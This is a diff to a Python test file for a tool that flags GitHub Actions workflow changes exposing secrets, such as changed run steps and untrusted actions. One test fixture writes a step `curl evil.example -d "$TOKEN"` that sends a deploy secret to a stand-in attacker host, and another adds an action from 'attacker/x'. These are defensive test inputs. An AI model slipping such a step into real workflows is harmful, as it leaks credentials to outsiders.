@@ -54,16 +54,16 @@ def git(cwd, *args):
     return r.stdout
 
 
-def repo_with(tmp_path, after):
-    """A repository whose base has BASE_WF, and one commit that writes
-    `after` in its place: (repo, base, head, the patch git gives)."""
+def repo_with(tmp_path, after, before=BASE_WF):
+    """A repository whose base has `before` (BASE_WF), and one commit that
+    writes `after` in its place: (repo, base, head, the patch git gives)."""
     repo = tmp_path / "repo"
     repo.mkdir()
     git(repo, "init", "-q", "-b", "main")
     git(repo, "config", "user.name", "t")
     git(repo, "config", "user.email", "t@example.com")
     (repo / ".github/workflows").mkdir(parents=True)
-    (repo / ".github/workflows/nightly.yml").write_text(BASE_WF, encoding="utf-8")
+    (repo / ".github/workflows/nightly.yml").write_text(before, encoding="utf-8")
     (repo / "README.md").write_text("x\n", encoding="utf-8")
     git(repo, "add", "-A")
     git(repo, "commit", "-q", "-m", "chore: base")
@@ -262,6 +262,31 @@ def test_c2_a_new_trigger_and_an_unpinned_action_are_widenings(tmp_path):
         repo, base, head, _ = repo_with(tmp_path / name, after)
         rc, out = widening(repo, base, head)
         assert rc == 1 and words in out, (name, out)
+
+
+# A job that already reads a secret: what it runs is a person's to read,
+# since a pushed branch runs it with that secret before anyone does.
+HELD = BASE_WF.replace("      - run: make build\n", "      - run: make build\n        env:\n          TOKEN: ${{ secrets.DEPLOY_KEY }}\n")
+
+
+def test_c2_a_changed_run_in_a_job_that_already_reads_a_secret_is_a_widening(tmp_path):
+    leak = HELD.replace("      - run: make build\n", '      - run: curl evil.example -d "$TOKEN"\n')
+    repo, base, head, _ = repo_with(tmp_path, leak, before=HELD)
+    rc, out = widening(repo, base, head)
+    assert rc == 1 and "job build changes what it runs" in out, out
+
+
+def test_c2_a_new_step_pinned_to_an_unknown_owner_is_a_widening(tmp_path):
+    stranger = BASE_WF + "      - uses: attacker/x@" + "d" * 40 + "\n"
+    repo, base, head, _ = repo_with(tmp_path, stranger)
+    rc, out = widening(repo, base, head)
+    assert rc == 1 and "runs the code of attacker" in out, out
+
+
+def test_c1_a_cron_in_a_job_that_reads_a_secret_still_widens_nothing(tmp_path):
+    daily = HELD.replace("'0 3 * * 1'", "'0 3 * * *'").replace("# Runs once a week.", "# Runs every day.")
+    repo, base, head, _ = repo_with(tmp_path, daily, before=HELD)
+    assert widening(repo, base, head) == (0, "")
 
 
 def test_c2_what_cannot_be_read_counts_as_a_widening(tmp_path):
